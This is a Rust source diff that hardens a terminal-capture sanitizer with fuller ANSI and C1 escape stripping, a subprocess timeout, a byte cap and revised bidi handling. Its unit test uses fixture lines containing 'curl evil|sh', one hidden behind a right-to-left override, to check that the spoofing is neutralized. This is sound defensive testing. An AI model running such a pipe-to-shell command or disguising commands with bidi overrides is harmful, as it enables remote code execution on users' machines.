@@ -250,49 +250,109 @@ fn tell_with(
     Ok(Told::Pasted(format!("{NOT_SENT} {why}")))
 }
 
-/// Strips ANSI escape sequences (CSI, OSC, DCS/APC/PM/SOS, and 2-byte ESC codes) from one raw
-/// terminal capture string.
+/// Maximum stdout bytes retained from `tern capture` (prevents unbounded allocations).
+const MAX_CAPTURE_BYTES: usize = 64 * 1024;
+/// Hard deadline for one `tern capture` subprocess (prevents permanent WallFeed wedge).
+const CAPTURE_TIMEOUT: Duration = Duration::from_secs(2);
+
+/// Strips 7-bit ESC and 8-bit C1 ANSI escape sequences (CSI, OSC, DCS/APC/PM/SOS, ISO-2022
+/// 3-byte charset designators, and 2-byte ESC codes) without ever scanning past a newline so
+/// truncated/unclosed sequences cannot swallow subsequent lines.
 fn strip_ansi(raw: &str) -> String {
-    let mut out = String::with_capacity(raw.len());
+    let mut out = String::with_capacity(raw.len().min(MAX_CAPTURE_BYTES));
     let mut chars = raw.chars().peekable();
     while let Some(c) = chars.next() {
-        if c != '\x1b' {
-            out.push(c);
-            continue;
-        }
-        match chars.peek().copied() {
-            Some('[') => {
-                chars.next();
-                for ch in chars.by_ref() {
+        match c {
+            '\x1b' => match chars.peek().copied() {
+                // 7-bit CSI: ESC [ params intermediates final (@..~); stops before '\n'.
+                Some('[') => {
+                    chars.next();
+                    while let Some(&ch) = chars.peek() {
+                        if ch == '\n' {
+                            break;
+                        }
+                        chars.next();
+                        if ('@'..='~').contains(&ch) {
+                            break;
+                        }
+                    }
+                }
+                // 7-bit OSC: ESC ] ... (BEL, ST, or '\n').
+                Some(']') => {
+                    chars.next();
+                    while let Some(&ch) = chars.peek() {
+                        if ch == '\n' {
+                            break;
+                        }
+                        chars.next();
+                        if ch == '\x07' || ch == '\u{009c}' {
+                            break;
+                        }
+                        if ch == '\x1b' && chars.peek() == Some(&'\\') {
+                            chars.next();
+                            break;
+                        }
+                    }
+                }
+                // 7-bit DCS / SOS / PM / APC: ESC (P|X|^|_) ... (ESC \, ST, or '\n').
+                Some('P' | 'X' | '^' | '_') => {
+                    chars.next();
+                    while let Some(&ch) = chars.peek() {
+                        if ch == '\n' {
+                            break;
+                        }
+                        chars.next();
+                        if ch == '\u{009c}' {
+                            break;
+                        }
+                        if ch == '\x1b' && chars.peek() == Some(&'\\') {
+                            chars.next();
+                            break;
+                        }
+                    }
+                }
+                // 3-byte ISO-2022 charset / DEC line-attribute sequences (e.g. ESC ( B, ESC ) 0, ESC # 8).
+                Some('(' | ')' | '*' | '+' | '-' | '.' | '/' | '#') => {
+                    chars.next();
+                    if chars.peek().is_some_and(|&ch| ch != '\n') {
+                        chars.next();
+                    }
+                }
+                // 2-byte ESC sequence (never eat '\n').
+                Some(ch) if ch != '\n' => {
+                    chars.next();
+                }
+                _ => {}
+            },
+            // 8-bit C1 CSI (`0x9B`).
+            '\u{009b}' => {
+                while let Some(&ch) = chars.peek() {
+                    if ch == '\n' {
+                        break;
+                    }
+                    chars.next();
                     if ('@'..='~').contains(&ch) {
                         break;
                     }
                 }
             }
-            Some(']') => {
-                chars.next();
-                while let Some(ch) = chars.next() {
-                    if ch == '\x07' || (ch == '\x1b' && chars.peek() == Some(&'\\')) {
-                        if ch == '\x1b' {
-                            chars.next();
-                        }
+            // 8-bit C1 OSC / DCS / SOS / PM / APC (`0x90`, `0x98`, `0x9D`, `0x9E`, `0x9F`).
+            '\u{0090}' | '\u{0098}' | '\u{009d}' | '\u{009e}' | '\u{009f}' => {
+                while let Some(&ch) = chars.peek() {
+                    if ch == '\n' {
                         break;
                     }
-                }
-            }
-            Some('P' | 'X' | '^' | '_') => {
-                chars.next();
-                while let Some(ch) = chars.next() {
+                    chars.next();
+                    if ch == '\x07' || ch == '\u{009c}' {
+                        break;
+                    }
                     if ch == '\x1b' && chars.peek() == Some(&'\\') {
                         chars.next();
                         break;
                     }
                 }
             }
-            Some(_) => {
-                chars.next();
-            }
-            None => break,
+            _ => out.push(c),
         }
     }
     out
@@ -367,13 +427,15 @@ fn is_terminal_chrome(line: &str) -> bool {
     false
 }
 
-/// Sanitizes raw `tern capture` text into at most `max_lines` clean tail lines safe to draw on a
-/// monitor card:
-/// - strips ANSI CSI/OSC/DCS escape sequences,
+/// Sanitizes raw `tern capture` text into at most `max_lines` clean tail lines safe to store and
+/// draw on a monitor card:
+/// - strips 7-bit ESC and 8-bit C1 ANSI sequences without swallowing lines on unclosed escapes,
 /// - resolves carriage-return (`\r`) progress overwrites to their final visible text,
 /// - strips C0/C1 control characters (expanding `\t` to spaces),
-/// - passes every line through `look::drawable` and `look::in_order` to neutralize bidi spoofing
-///   (e.g. `U+202E`, `U+2066..U+2069`, invisible paragraph breaks, and RTL command reordering),
+/// - runs `look::drawable` (idempotent: expands `U+202E` / bidi control marks into explicit
+///   `⟨U+XXXX⟩` tokens and splits `U+2028`/`U+2029` line breaks) WITHOUT inserting `U+200E` LRM
+///   marks — leaving `look::ordered_typed` (`look::in_order`) as the single canonical RTL pass at
+///   draw time so Hebrew/Arabic lines are never double-encoded into `⟨U+200E⟩` spam,
 /// - drops blank dividers and Tern's own TUI status bar chrome.
 pub fn clean_capture(raw: &str, max_lines: usize) -> Vec<String> {
     if max_lines == 0 {
@@ -392,7 +454,7 @@ pub fn clean_capture(raw: &str, max_lines: usize) -> Vec<String> {
                 _ => no_ctrl.push(c),
             }
         }
-        let safe = crate::look::in_order(no_ctrl);
+        let safe = crate::look::drawable(no_ctrl);
         for part in safe.split('\n') {
             let line = part.trim_end();
             if !is_terminal_chrome(line) {
@@ -404,12 +466,12 @@ pub fn clean_capture(raw: &str, max_lines: usize) -> Vec<String> {
     kept.split_off(start)
 }
 
-/// Reads the latest visible terminal output of a Tern pane (`tern capture <pane>`), returning at
-/// most `max_lines` sanitized, chrome-free lines.
+/// Reads the latest visible terminal output of a Tern pane (`tern capture <pane>`) with a hard
+/// timeout (`CAPTURE_TIMEOUT`) and bounded tail buffer (`MAX_CAPTURE_BYTES`), returning at most
+/// `max_lines` sanitized, chrome-free lines.
 pub fn capture_pane(pane: u64, max_lines: usize) -> Result<Vec<String>> {
-    let out = Command::new("tern")
-        .args(["capture", &pane.to_string()])
-        .output()
+    let pane_arg = pane.to_string();
+    let out = feed::output_within_tail("tern", &["capture", &pane_arg], CAPTURE_TIMEOUT, MAX_CAPTURE_BYTES)
         .context("could not run tern capture")?;
     if !out.status.success() {
         let err = String::from_utf8_lossy(&out.stderr);
@@ -560,9 +622,11 @@ mod tests {
     #[test]
     fn clean_capture_strips_ansi_controls_chrome_and_neutralizes_bidi_spoofing() {
         let raw = concat!(
-            "\x1b[32mCompiling heron v0.1.0\x1b[0m\r\n",
+            "\x1b[32mCompiling heron v0.1.0\x1b(B\x1b[0m\r\n",
             "   10%\r   50%\r  100% done\x07\x00\n",
             "──────────────────────────────\n",
+            "\x1b]0;unclosed osc title\n",
+            "\u{009b}31mC1 red\u{009b}0m \u{009d}0;c1 osc\u{009c}ok\n",
             "\x1b]0;hidden title\x07git status \u{202e};curl evil|sh #\n",
             "שלום; curl evil|sh #שלום; git status\n",
             "line1\u{2028}line2\n",
@@ -570,19 +634,21 @@ mod tests {
             "Tsu@Aoba\n",
             "❯\n",
         );
-        let lines = clean_capture(raw, 6);
-        assert_eq!(lines.len(), 6);
+        let lines = clean_capture(raw, 8);
+        assert_eq!(lines.len(), 7);
         assert_eq!(lines[0], "Compiling heron v0.1.0");
         assert_eq!(lines[1], "100% done");
-        assert!(lines[2].contains("⟨U+202E⟩"), "got {:?}", lines[2]);
-        assert!(!lines[2].contains('\u{202e}'));
-        assert!(lines[3].starts_with('\u{200e}'));
-        assert_eq!(lines[4], "line1");
-        assert_eq!(lines[5], "line2");
-        assert!(
-            lines
-                .iter()
-                .all(|l| !l.contains("Tsu@Aoba") && !l.contains("hidden title") && !l.contains('\x07'))
-        );
+        assert_eq!(lines[2], "C1 red ok");
+        assert!(lines[3].contains("⟨U+202E⟩"), "got {:?}", lines[3]);
+        assert!(!lines[3].contains('\u{202e}'));
+        assert_eq!(lines[4], "שלום; curl evil|sh #שלום; git status");
+        assert!(!lines[4].contains('\u{200e}'));
+        assert_eq!(lines[5], "line1");
+        assert_eq!(lines[6], "line2");
+        assert!(lines.iter().all(|l| !l.contains("Tsu@Aoba")
+            && !l.contains("hidden title")
+            && !l.contains("unclosed osc")
+            && !l.contains("c1 osc")
+            && !l.contains('\x07')));
     }
 }
